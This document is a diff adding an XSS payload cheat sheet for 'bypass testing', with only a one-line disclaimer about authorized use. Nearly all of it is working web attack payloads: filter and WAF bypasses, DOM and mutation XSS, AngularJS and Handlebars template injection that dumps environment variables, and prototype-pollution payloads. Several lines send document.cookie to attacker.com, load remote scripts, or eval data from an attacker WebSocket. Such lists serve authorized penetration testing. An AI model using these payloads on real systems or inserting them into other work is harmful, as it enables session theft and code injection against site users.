@@ -1,0 +1,120 @@
+# Advanced XSS Payloads for Bypass Testing
+# Use only on authorized systems with proper permission
+
+# Filter Bypass - No Quotes
+<script>alert(String.fromCharCode(88,83,83))</script>
+<img src=x onerror=alert(/XSS/)>
+<svg/onload=alert(/XSS/)>
+
+# Filter Bypass - No Parentheses
+<script>onerror=alert;throw 1</script>
+<script>{onerror=alert}throw 1</script>
+
+# Filter Bypass - No Alert
+<script>prompt(1)</script>
+<script>confirm(1)</script>
+<script>console.log(document.cookie)</script>
+
+# WAF Bypass Techniques
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<form><button formaction=javascript:alert(1)>click
+<input type="hidden" accesskey="X" onclick="alert(1)">
+<link rel="import" href="data:text/html,<script>alert(1)</script>">
+
+# DOM-based XSS
+<script>eval(location.hash.slice(1))</script>
+<script>document.write(location.hash.slice(1))</script>
+<script>eval(decodeURIComponent(location.search.slice(1)))</script>
+
+# mXSS (Mutation XSS)
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<listing>&lt;img src=1 onerror=alert(1)&gt;</listing>
+
+# Browser-Specific Payloads
+<script src=//brutelogic.com.br/1.js></script>
+<link rel=import href=//brutelogic.com.br/1>
+<base href=javascript:alert(1)//>
+
+# Context-Specific Payloads
+# JavaScript Context
+';alert(1)//
+";alert(1)//
+\';alert(1)//
+\";alert(1)//
+
+# URL Context
+javascript:alert(1)
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+# CSS Context
+</style><script>alert(1)</script>
+background:url("javascript:alert(1)")
+expression(alert(1))
+
+# AngularJS Payloads
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+{{7*7}}
+{{this.toString.constructor.prototype.toString=this.toString.constructor.prototype.call;["a"].map(alert);}}
+
+# React/JSX Payloads
+<div dangerouslySetInnerHTML={{__html: '<img src=x onerror=alert(1)>'}}></div>
+
+# Template Engine Payloads
+# Handlebars
+{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return JSON.stringify(process.env);"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}
+
+# Server-Side Template Injection
+${7*7}
+{{7*7}}
+<%= 7*7 %>
+${{7*7}}
+#{7*7}
+*{7*7}
+
+# Content-Type Specific
+# JSON Payload
+{"test":"<script>alert(1)</script>"}
+
+# XML Payload
+<![CDATA[<script>alert(1)</script>]]>
+
+# SQL Injection to XSS
+<script>alert(1)</script>
+' OR '<script>alert(1)</script>'='
+
+# File Upload XSS
+GIF89a/*<script>alert(1)</script>*/
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"/>
+
+# URL Fragment Payloads
+#<script>alert(1)</script>
+#<img src=x onerror=alert(1)>
+
+# PostMessage XSS
+<script>window.postMessage('<script>alert(1)</script>','*')</script>
+
+# Service Worker XSS
+<script>navigator.serviceWorker.register('data:text/javascript,alert(1)')</script>
+
+# WebSocket XSS
+<script>ws = new WebSocket('ws://attacker.com');ws.onmessage = e => eval(e.data)</script>
+
+# Blind XSS Payloads (for callback testing)
+<script>document.write('<img src="http://attacker.com/xss?cookie='+document.cookie+'">')</script>
+<script>fetch('http://attacker.com/xss?cookie='+document.cookie)</script>
+<script>new Image().src='http://attacker.com/xss?cookie='+document.cookie</script>
+
+# Length-Limited Payloads
+<script src=//Ǌ.ws></script>
+<svg onload=alert(1)>
+<img src onerror=alert(1)>
+<q/oncut=alert(1)>
+
+# Prototype Pollution to XSS
+?__proto__[innerHTML]=<img/src/onerror=alert(1)>
+constructor[prototype][innerHTML]=<img/src/onerror=alert(1)>
+
+# Import Map XSS
+<script type="importmap">{"imports":{"test":"data:text/javascript,alert(1)"}}</script><script type="module">import"test"</script>
